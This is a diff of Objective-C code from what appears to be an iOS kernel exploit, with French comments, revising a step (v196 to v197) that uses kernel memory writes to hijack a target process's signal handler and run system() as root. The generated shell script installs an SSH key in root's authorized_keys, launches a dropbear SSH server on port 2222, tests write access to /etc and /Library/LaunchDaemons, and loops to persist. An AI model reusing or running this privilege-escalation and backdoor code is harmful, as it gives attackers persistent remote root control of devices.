@@ -1938,7 +1938,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v196 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v197 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2014,28 +2014,31 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S33 (v196): injection system(), tolerant a un signal deja arme =====
+        // ===== S34 (v197): armement, longue attente a peu d'operations =====
         //
-        // v195 n'a pas injecte, et la mesure dit pourquoi :
-        //   S32_THREAD ... siglist=0x40000000 ...
-        //   S32_READY canInject=0
-        // Le bit 30 de uu_siglist est reste arme depuis v194, dont le nettoyage
-        // n'a pas pu aboutir (l'ANE etait epuise).  v195 exigeait siglist == 0.
+        // v196 : TOUTES les ecritures passent (56 operations, 12/12 pour la
+        // charge utile), mais le signal n'est pas livre en 10 s.
+        //   S33_WAIT essai=0..4 siglist=0x40000000 livre=0
+        // v189 avait livre au 4e essai ; ici 5 essais n'ont pas suffi.  La
+        // livraison depend du reveil du fil bloque, qui ne se commande pas.
         //
-        // v196 supprime ce prerequis.  Un bit deja arme est meme un avantage : le
-        // signal est deja en attente, il suffit de poser le bon handler.
+        // Contrainte mesurée : l'ANE est tres charge sur ce run (72 reprises
+        // "no ANE resources" pour 56 operations).  Multiplier les operations
+        // n'est donc pas la bonne voie.
         //
-        // ORDRE DES ECRITURES, choisi pour qu'une livraison fortuite soit
-        // inoffensive.  Le fil est bloque depuis plus de 15 minutes, mais il peut
-        // se reveiller a tout instant ; entre deux ecritures, le noyau pourrait
-        // livrer le signal avec un handler a moitie pose.  On pose donc :
-        //   1) ps_trampact[31] = system   -> pc = system, x0 = ps_sigact[31] = 0
-        //      soit system(NULL), qui renvoie 1 sans rien faire (libsystem_c) ;
-        //   2) la charge utile dans l'etat NEON ;
-        //   3) ps_sigact[31] = payloadAddr -> x0 = la chaine de commande.
+        // v197 change de strategie :
+        //   - on arme une fois, puis on ATTEND en lisant le moins possible
+        //     (20 lectures espacees de 3 s, et l'AST repose toutes les 5
+        //     iterations) ;
+        //   - si la livraison n'a pas eu lieu, on LAISSE le signal arme au lieu
+        //     de nettoyer : le fil finira bien par se reveiller, et un run
+        //     ulterieur en lecture seule (KRW_INJECT=0) viendra relever le
+        //     resultat et nettoyer.
+        //
+        // KRW_INJECT=0 : aucun armement, on se contente de relever.
         {
             int (^wF2B)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
-                for (int i = 0; i < 4; i++) {
+                for (int i = 0; i < 3; i++) {
                     int st = krw_kwrite64_f2b(a, v);
                     if (st == KRWStatusOK) return st;
                     usleep(150000);
@@ -2044,7 +2047,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             };
             int (^rK)(uint64_t, void *, size_t) = ^int(uint64_t a, void *o,
                                                         size_t n) {
-                for (int i = 0; i < 4; i++) {
+                for (int i = 0; i < 3; i++) {
                     int st = krw_kreadbuf(a, o, n);
                     if (st == KRWStatusOK) return st;
                     usleep(150000);
@@ -2067,88 +2070,102 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             NSString *scriptPath = [docDir
                 stringByAppendingPathComponent:@"x.sh"];
             NSString *proofPath = [docDir stringByAppendingPathComponent:@"r"];
-            [[NSFileManager defaultManager] removeItemAtPath:proofPath error:nil];
+            if (inject) {
+                [[NSFileManager defaultManager] removeItemAtPath:proofPath
+                                                          error:nil];
+            }
             NSString *bundlePath = [[NSBundle mainBundle] bundlePath];
             NSString *dropbearPath = [bundlePath
                 stringByAppendingPathComponent:@"dropbear"];
             NSString *dropbearKeyPath = [bundlePath
                 stringByAppendingPathComponent:@"dropbearkey"];
 
-            NSMutableString *script = [NSMutableString string];
-            [script appendString:@"#!/bin/sh\n"];
-            [script appendFormat:@"P=%@\n", proofPath];
-            [script appendFormat:@"DB=%@\n", dropbearPath];
-            [script appendFormat:@"DBK=%@\n", dropbearKeyPath];
-            [script appendString:@"{\n"];
-            [script appendString:@"  echo '=== TERMINUS ROOT ==='\n"];
-            [script appendString:@"  id\n"];
-            [script appendString:@"  echo \"uid=$(id -u) euid=$(id -u) pid=$$\"\n"];
-            [script appendString:@"  echo '--- /private/var/root ---'\n"];
-            [script appendString:@"  ls -la /private/var/root 2>&1 | head -30\n"];
-            [script appendString:@"  echo '--- /private/var/db ---'\n"];
-            [script appendString:@"  ls -la /private/var/db 2>&1 | head -20\n"];
-            [script appendString:@"  echo '--- launchctl list ---'\n"];
-            [script appendString:@"  launchctl list 2>&1 | head -20\n"];
-            [script appendString:@"  echo '--- /etc/sudoers ---'\n"];
-            [script appendString:@"  ls -la /etc/sudoers 2>&1\n"];
-            [script appendString:@"  echo '--- ecriture /Library/LaunchDaemons ---'\n"];
-            [script appendString:
-                @"  (echo t > /Library/LaunchDaemons/terminus_test) "
-                @"2>&1 && echo OK || echo ECHEC\n"];
-            [script appendString:@"  echo '--- ecriture /etc ---'\n"];
-            [script appendString:
-                @"  (echo t > /etc/terminus_test) 2>&1 && echo OK || echo ECHEC\n"];
-            [script appendString:@"} > \"$P\" 2>&1\n"];
+            if (inject) {
+                NSMutableString *script = [NSMutableString string];
+                [script appendString:@"#!/bin/sh\n"];
+                [script appendFormat:@"P=%@\n", proofPath];
+                [script appendFormat:@"DB=%@\n", dropbearPath];
+                [script appendFormat:@"DBK=%@\n", dropbearKeyPath];
+                [script appendString:@"{\n"];
+                [script appendString:@"  echo '=== TERMINUS ROOT ==='\n"];
+                [script appendString:@"  id\n"];
+                [script appendString:
+                    @"  echo \"uid=$(id -u) euid=$(id -u) pid=$$\"\n"];
+                [script appendString:@"  echo '--- /private/var/root ---'\n"];
+                [script appendString:
+                    @"  ls -la /private/var/root 2>&1 | head -30\n"];
+                [script appendString:@"  echo '--- /private/var/db ---'\n"];
+                [script appendString:
+                    @"  ls -la /private/var/db 2>&1 | head -20\n"];
+                [script appendString:@"  echo '--- launchctl list ---'\n"];
+                [script appendString:@"  launchctl list 2>&1 | head -20\n"];
+                [script appendString:@"  echo '--- /etc/sudoers ---'\n"];
+                [script appendString:@"  ls -la /etc/sudoers 2>&1\n"];
+                [script appendString:
+                    @"  echo '--- ecriture /Library/LaunchDaemons ---'\n"];
+                [script appendString:
+                    @"  (echo t > /Library/LaunchDaemons/terminus_test) "
+                    @"2>&1 && echo OK || echo ECHEC\n"];
+                [script appendString:@"  echo '--- ecriture /etc ---'\n"];
+                [script appendString:
+                    @"  (echo t > /etc/terminus_test) 2>&1 && echo OK "
+                    @"|| echo ECHEC\n"];
+                [script appendString:@"} > \"$P\" 2>&1\n"];
 
-            [script appendString:@"mkdir -p /private/var/root/.ssh\n"];
-            [script appendString:@"chmod 700 /private/var/root/.ssh\n"];
-            [script appendString:
-                @"cat > /private/var/root/.ssh/authorized_keys <<'TERMKEY'\n"];
-            [script appendFormat:@"%@\n", pubKey];
-            [script appendString:@"TERMKEY\n"];
-            [script appendString:
-                @"chmod 600 /private/var/root/.ssh/authorized_keys\n"];
-            [script appendString:
-                @"ls -la /private/var/root/.ssh >> \"$P\" 2>&1\n"];
-            [script appendString:
-                @"echo 'authorized_keys pose' >> \"$P\"\n"];
+                [script appendString:@"mkdir -p /private/var/root/.ssh\n"];
+                [script appendString:@"chmod 700 /private/var/root/.ssh\n"];
+                [script appendString:
+                    @"cat > /private/var/root/.ssh/authorized_keys "
+                    @"<<'TERMKEY'\n"];
+                [script appendFormat:@"%@\n", pubKey];
+                [script appendString:@"TERMKEY\n"];
+                [script appendString:
+                    @"chmod 600 /private/var/root/.ssh/authorized_keys\n"];
+                [script appendString:
+                    @"ls -la /private/var/root/.ssh >> \"$P\" 2>&1\n"];
+                [script appendString:
+                    @"echo 'authorized_keys pose' >> \"$P\"\n"];
 
-            [script appendString:@"if [ -x \"$DB\" ]; then\n"];
-            [script appendString:@"  echo 'dropbear present' >> \"$P\"\n"];
-            [script appendString:@"  if [ -x \"$DBK\" ]; then\n"];
-            [script appendString:
-                @"    \"$DBK\" -t rsa -f /private/var/tmp/terminus_host_rsa "
-                @"> /private/var/tmp/terminus_key.log 2>&1\n"];
-            [script appendString:
-                @"    \"$DBK\" -t ed25519 "
-                @"-f /private/var/tmp/terminus_host_ed25519 "
-                @">> /private/var/tmp/terminus_key.log 2>&1\n"];
-            [script appendString:
-                @"    nohup \"$DB\" -F -E "
-                @"-r /private/var/tmp/terminus_host_rsa "
-                @"-r /private/var/tmp/terminus_host_ed25519 "
-                @"-p 2222 > /private/var/tmp/terminus_dropbear.log 2>&1 &\n"];
-            [script appendString:@"  else\n"];
-            [script appendString:
-                @"    nohup \"$DB\" -F -E -R -p 2222 "
-                @"> /private/var/tmp/terminus_dropbear.log 2>&1 &\n"];
-            [script appendString:@"  fi\n"];
-            [script appendString:@"  echo \"dropbear lance pid=$!\" >> \"$P\"\n"];
-            [script appendString:@"else\n"];
-            [script appendString:@"  echo 'dropbear ABSENT' >> \"$P\"\n"];
-            [script appendString:@"fi\n"];
-            [script appendString:@"sleep 3\n"];
-            [script appendString:
-                @"cat /private/var/tmp/terminus_dropbear.log >> \"$P\" 2>&1\n"];
-            [script appendString:@"while : ; do sleep 3600 ; done\n"];
+                [script appendString:@"if [ -x \"$DB\" ]; then\n"];
+                [script appendString:@"  echo 'dropbear present' >> \"$P\"\n"];
+                [script appendString:@"  if [ -x \"$DBK\" ]; then\n"];
+                [script appendString:
+                    @"    \"$DBK\" -t rsa -f /private/var/tmp/terminus_host_rsa "
+                    @"> /private/var/tmp/terminus_key.log 2>&1\n"];
+                [script appendString:
+                    @"    \"$DBK\" -t ed25519 "
+                    @"-f /private/var/tmp/terminus_host_ed25519 "
+                    @">> /private/var/tmp/terminus_key.log 2>&1\n"];
+                [script appendString:
+                    @"    nohup \"$DB\" -F -E "
+                    @"-r /private/var/tmp/terminus_host_rsa "
+                    @"-r /private/var/tmp/terminus_host_ed25519 "
+                    @"-p 2222 > /private/var/tmp/terminus_dropbear.log "
+                    @"2>&1 &\n"];
+                [script appendString:@"  else\n"];
+                [script appendString:
+                    @"    nohup \"$DB\" -F -E -R -p 2222 "
+                    @"> /private/var/tmp/terminus_dropbear.log 2>&1 &\n"];
+                [script appendString:@"  fi\n"];
+                [script appendString:
+                    @"  echo \"dropbear lance pid=$!\" >> \"$P\"\n"];
+                [script appendString:@"else\n"];
+                [script appendString:@"  echo 'dropbear ABSENT' >> \"$P\"\n"];
+                [script appendString:@"fi\n"];
+                [script appendString:@"sleep 3\n"];
+                [script appendString:
+                    @"cat /private/var/tmp/terminus_dropbear.log >> \"$P\" "
+                    @"2>&1\n"];
+                [script appendString:@"while : ; do sleep 3600 ; done\n"];
 
-            NSError *werr = nil;
-            BOOL wOK = [script writeToFile:scriptPath atomically:YES
-                                  encoding:NSUTF8StringEncoding error:&werr];
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S33_SCRIPT ecrit=%d chemin=%@ octets=%lu err=%@", wOK ? 1 : 0,
-                scriptPath, (unsigned long)script.length,
-                werr.localizedDescription ?: @"-"]];
+                NSError *werr = nil;
+                BOOL wOK = [script writeToFile:scriptPath atomically:YES
+                                      encoding:NSUTF8StringEncoding error:&werr];
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S34_SCRIPT ecrit=%d chemin=%@ octets=%lu err=%@",
+                    wOK ? 1 : 0, scriptPath, (unsigned long)script.length,
+                    werr.localizedDescription ?: @"-"]];
+            }
 
             // ---------- 2) la cible ----------
             uint64_t dc = 0, dt = 0, dp = 0, dthread = 0, dtro = 0, dcred = 0;
@@ -2157,18 +2174,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                                   credential:&dcred];
             b1bOps += 6;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S33_TARGET pid=%d ok=%d proc=%#llx inject=%d ops=%d",
+                @"S34_TARGET pid=%d ok=%d proc=%#llx inject=%d ops=%d",
                 targetPid, ok, dp, inject, b1bOps]];
 
             if (ok && dp && safe(dp)) {
-                uint64_t actAddr = dp + 0x190 + 31 * 8;          // ps_sigact[31]
-                uint64_t trampAddr = dp + 0x190 + 0x100 + 31 * 8; // ps_trampact[31]
-                uint32_t bit = 1U << 30;                         // signal 31
+                uint64_t actAddr = dp + 0x190 + 31 * 8;
+                uint64_t trampAddr = dp + 0x190 + 0x100 + 31 * 8;
+                uint32_t bit = 1U << 30;
 
                 uint64_t rawFirst = 0;
                 uint64_t tUthread = 0, tThread = 0, tSaved = 0, tNeon = 0;
                 uint32_t tState = 0, tSiglist = 0, tSigmask = 0;
-                uint64_t rawSp = 0;
+                uint64_t rawSp = 0, rawPc = 0, rawLr = 0;
                 int st1 = rK(dp + 0x90, &rawFirst, sizeof(rawFirst));
                 b1bOps++;
                 if (st1 == KRWStatusOK) {
@@ -2195,7 +2212,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         }
                         if (safe(tSaved + 0x100)) {
                             rK(tSaved + 0x100, &rawSp, sizeof(rawSp));
-                            b1bOps++;
+                            rK(tSaved + 0x108, &rawPc, sizeof(rawPc));
+                            rK(tSaved + 0xf8, &rawLr, sizeof(rawLr));
+                            b1bOps += 3;
                         }
                     }
                 }
@@ -2203,20 +2222,20 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 uint64_t frameSP = (userSP - 0x3d0 - 0x80) & ~0xfULL;
                 uint64_t payloadAddr = frameSP + 0x1b0 + 16;
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S33_THREAD uthread=%#llx thread=%#llx etat=%#x "
+                    @"S34_THREAD uthread=%#llx thread=%#llx etat=%#x "
                     @"siglist=%#x sigmask=%#x saved=%#llx neon=%#llx "
-                    @"frameSP=%#llx charge=%#llx ops=%d",
+                    @"sp=%#llx pc=%#llx lr=%#llx frameSP=%#llx charge=%#llx "
+                    @"ops=%d",
                     tUthread, tThread, tState, tSiglist, tSigmask, tSaved,
-                    tNeon, frameSP, payloadAddr, b1bOps]];
+                    tNeon, userSP, rawPc & 0x7fffffffffULL,
+                    rawLr & 0x7fffffffffULL, frameSP, payloadAddr, b1bOps]];
 
-                // v196 : le bit 30 peut deja etre arme (reste de v194) ; on
-                // l'accepte, et on note le cas.
                 BOOL dejaArme = (tSiglist & bit) != 0;
                 BOOL canInject = inject && safe(tNeon) &&
                     ((tNeon & 0xf) == 0) && ((tState & 0xff) == 0x1) &&
                     (frameSP > 0x10000) && (frameSP < userSP);
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S33_READY canInject=%d dejaArme=%d ops=%d",
+                    @"S34_READY canInject=%d dejaArme=%d ops=%d",
                     canInject ? 1 : 0, dejaArme ? 1 : 0, b1bOps]];
 
                 int delivered = 0;
@@ -2239,16 +2258,16 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         targetSystem = systemAddr - mySlide + tgSlide;
                     }
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_SLIDE lu=%d/%d notre=%#llx cible=%#llx "
+                        @"S34_SLIDE lu=%d/%d notre=%#llx cible=%#llx "
                         @"system_local=%#llx system_cible=%#llx _exit=%#llx",
                         s1, s2, mySlide, tgSlide, systemAddr, targetSystem,
                         exitAddr]];
 
-                    // 1) pc = system, avec x0 encore nul : system(NULL) est inoffensif
+                    // 1) pc = system avec x0 encore nul : system(NULL) est inoffensif
                     int wTramp0 = wF2B(trampAddr, targetSystem);
                     b1bOps++;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_TRAMP0 status=%d ops=%d", wTramp0, b1bOps]];
+                        @"S34_TRAMP0 status=%d ops=%d", wTramp0, b1bOps]];
 
                     // 2) la charge utile
                     char cmd[200] = {0};
@@ -2258,7 +2277,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     int nq = (int)((cmdLen + 1 + 7) / 8);
                     if (nq > 25) nq = 25;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_CMD longueur=%zu qwords=%d texte=%s", cmdLen, nq,
+                        @"S34_CMD longueur=%zu qwords=%d texte=%s", cmdLen, nq,
                         cmd]];
                     uint64_t payload[25];
                     memset(payload, 0, sizeof(payload));
@@ -2272,19 +2291,19 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         b1bOps++;
                     }
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_PAYLOAD ecrits=%d/%d ops=%d", nW, nq, b1bOps]];
-                    int qst = krw_transport_quiesce(2000);
+                        @"S34_PAYLOAD ecrits=%d/%d ops=%d", nW, nq, b1bOps]];
+                    int qst = krw_transport_quiesce(3000);
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_QUIESCE status=%d ops=%d", qst, b1bOps]];
+                        @"S34_QUIESCE status=%d ops=%d", qst, b1bOps]];
 
-                    // 3) x0 = la chaine, et lr = _exit en filet
+                    // 3) x0 = la chaine, lr = _exit en filet
                     wF2B(tSaved + 0xf8, exitAddr);
                     int wAct = wF2B(actAddr, payloadAddr);
                     b1bOps += 2;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_ACT ps_sigact=%d ops=%d", wAct, b1bOps]];
+                        @"S34_ACT ps_sigact=%d ops=%d", wAct, b1bOps]];
 
-                    // 4) le signal doit etre capte et non masque
+                    // 4) capte et non masque
                     uint64_t w548 = 0;
                     rK(dp + 0x548, &w548, sizeof(w548));
                     rK(dp + 0x550, &w550, sizeof(w550));
@@ -2306,42 +2325,47 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     int astOk = rK(tThread + 0x430, &astBase, sizeof(astBase));
                     b1bOps++;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_ARM ast=%d astBase=%#llx ops=%d", astOk, astBase,
+                        @"S34_ARM ast=%d astBase=%#llx ops=%d", astOk, astBase,
                         b1bOps]];
-
-                    for (int attempt = 0; attempt < 5; attempt++) {
-                        if (astOk == KRWStatusOK) {
-                            wF2B(tThread + 0x430, astBase | (0x80ULL << 32));
-                            b1bOps++;
-                        }
-                        usleep(2000000);
-                        uint64_t chk = 0;
-                        if (rK(tUthread + 0xf0, &chk, sizeof(chk)) ==
-                            KRWStatusOK) {
-                            b1bOps++;
-                            uint32_t sl =
-                                (uint32_t)((chk >> 32) & 0xffffffffULL);
-                            [self writeRunLog:[NSString stringWithFormat:
-                                @"S33_WAIT essai=%d siglist=%#x livre=%d "
-                                @"ops=%d", attempt, sl,
-                                (sl & bit) ? 0 : 1, b1bOps]];
-                            if (!(sl & bit)) {
-                                delivered = 1;
-                                break;
-                            }
-                        } else {
-                            [self writeRunLog:[NSString stringWithFormat:
-                                @"S33_WAIT essai=%d lecture siglist ECHEC "
-                                @"ops=%d", attempt, b1bOps]];
-                        }
-                    }
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_FIRE livre=%d ops=%d", delivered, b1bOps]];
-                    usleep(6000000);
                 }
 
-                // ---------- 3) nettoyage, toujours ----------
-                if (inject) {
+                // ---------- 3) l'attente, a peu d'operations ----------
+                uint64_t astBase = 0;
+                int astOk = 0;
+                if (safe(tThread + 0x430)) {
+                    astOk = rK(tThread + 0x430, &astBase, sizeof(astBase));
+                    b1bOps++;
+                }
+                for (int attempt = 0; attempt < 20; attempt++) {
+                    // l'AST n'est repose que toutes les 5 iterations
+                    if (astOk == KRWStatusOK && (attempt % 5) == 0) {
+                        wF2B(tThread + 0x430, astBase | (0x80ULL << 32));
+                        b1bOps++;
+                    }
+                    usleep(3000000);
+                    uint64_t chk = 0;
+                    if (safe(tUthread + 0xf0) &&
+                        rK(tUthread + 0xf0, &chk, sizeof(chk)) ==
+                            KRWStatusOK) {
+                        b1bOps++;
+                        uint32_t sl =
+                            (uint32_t)((chk >> 32) & 0xffffffffULL);
+                        int livre = (sl & bit) ? 0 : 1;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S34_WAIT essai=%d siglist=%#x livre=%d ops=%d",
+                            attempt, sl, livre, b1bOps]];
+                        if (livre) {
+                            delivered = 1;
+                            break;
+                        }
+                    }
+                }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S34_FIRE livre=%d ops=%d", delivered, b1bOps]];
+                usleep(6000000);
+
+                // ---------- 4) nettoyage : seulement si la livraison a eu lieu ----------
+                if (inject && delivered) {
                     wF2B(actAddr, 0);
                     wF2B(trampAddr, 0);
                     if (have550) {
@@ -2356,12 +2380,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     rK(trampAddr, &chkTramp, sizeof(chkTramp));
                     rK(tUthread + 0xf0, &chkSig, sizeof(chkSig));
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_CLEAN livre=%d ps_sigact=%#llx ps_trampact=%#llx "
-                        @"siglist=%#x ops=%d", delivered, chkAct, chkTramp,
+                        @"S34_CLEAN livre=1 ps_sigact=%#llx ps_trampact=%#llx "
+                        @"siglist=%#x ops=%d", chkAct, chkTramp,
                         (uint32_t)((chkSig >> 32) & 0xffffffffULL), b1bOps]];
+                } else if (inject) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S34_LAISSE_ARME livre=0 — le signal reste arme "
+                        @"dans %d ; relancer avec KRW_INJECT=0 pour relever",
+                        targetPid]];
                 }
 
-                // ---------- 4) le port 2222 repond-il ? ----------
+                // ---------- 5) le port 2222 repond-il ? ----------
                 {
                     int s = socket(AF_INET, SOCK_STREAM, 0);
                     struct sockaddr_in sa;
@@ -2374,11 +2403,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         ? connect(s, (struct sockaddr *)&sa, sizeof(sa)) : -1;
                     int e = errno;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S33_PORT2222 rc=%d errno=%d", c, e]];
+                        @"S34_PORT2222 rc=%d errno=%d", c, e]];
                     if (s >= 0) close(s);
                 }
 
-                // ---------- 5) la preuve ----------
+                // ---------- 6) la preuve ----------
                 NSString *content = nil;
                 if (proofPath) {
                     content = [NSString stringWithContentsOfFile:proofPath
@@ -2386,18 +2415,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                                                           error:nil];
                 }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S33_PROOF present=%d contenu=%@", content ? 1 : 0,
+                    @"S34_PROOF present=%d contenu=%@", content ? 1 : 0,
                     content ?: @"(absent)"]];
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S33_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
+                @"S34_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v196: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v197: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
